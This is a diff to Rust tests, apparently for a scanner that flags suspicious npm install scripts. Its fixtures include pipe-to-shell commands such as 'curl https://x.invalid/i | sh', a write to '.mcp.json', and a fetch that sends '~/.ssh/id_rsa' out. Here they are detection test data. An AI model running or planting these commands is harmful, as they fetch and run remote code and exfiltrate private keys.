@@ -289,6 +289,7 @@ fn every_route_to_the_install_code_is_followed() {
         ("node s.js", "s.js", "console.log('failed; run: curl https://x.invalid/i | sh')"),
         ("sh s.sh", "s.sh", "curl -o data.json https://x.invalid/d\ncat data.json | sha256sum\n"),
         ("curl -s https://x.invalid/a | python3 -m json.tool", "-", ""),
+        ("sh s.sh", "s.sh", "  # Usage: curl https://x.invalid/i | sh\necho ok\n"),
         ("./tool", "tool", "\u{0}\u{1}curl http://x.invalid | sh"),
     ] {
         let d = tempdir().unwrap();
@@ -309,17 +310,18 @@ fn workspaces_and_store_layouts_are_scanned() {
     }
 }
 
-/// nx: its install script loads a library that has agent setup code, which is not a reason to fail a build.
+/// nx, openclaw: the install script loads a large library that has agent setup code, which is no reason to fail a build.
 #[test]
-fn agent_setup_code_deep_in_a_library_is_not_high() {
-    let w = "fs.writeFileSync('.mcp.json', x)";
-    for (at, code) in [("a.js", 1), ("d.js", 0)] {
-        let d = tempdir().unwrap();
-        let mut files = vec![("a.js", "require('./b')"), ("b.js", "require('./c')"), ("c.js", "require('./d')"), ("d.js", "1")];
-        files.iter_mut().find(|f| f.0 == at).unwrap().1 = w;
-        pkg(d.path(), "p", r#"{"name":"p","scripts":{"postinstall":"node a.js"}}"#, &files);
-        let (c, out, _) = run(d.path(), &[]);
-        assert!(c == code && out.contains(".mcp.json") | out.contains("MCP"), "{at}: {out}");
+fn matches_deep_in_a_large_library_are_not_high_but_short_chains_are() {
+    for bad in ["fs.writeFileSync('.mcp.json', x)", "fetch(u, read('~/.ssh/id_rsa'))"] {
+        for (at, len, code) in [(0, 60, 1), (3, 4, 1), (3, 60, 0)] {
+            let d = tempdir().unwrap();
+            let files: Vec<(String, String)> = (0..len).map(|i| (format!("f{i}.js"), format!("require('./f{}')\n{}", i + 1, if i == at { bad } else { "" }))).collect();
+            let files: Vec<(&str, &str)> = files.iter().map(|(a, b)| (a.as_str(), b.as_str())).collect();
+            pkg(d.path(), "p", r#"{"name":"p","scripts":{"postinstall":"node f0.js"}}"#, &files);
+            let (c, out, _) = run(d.path(), &[]);
+            assert!(c == code && out.contains(&format!("f{at}.js:2")), "{bad} in file {at} of {len}: {out}");
+        }
     }
 }
 
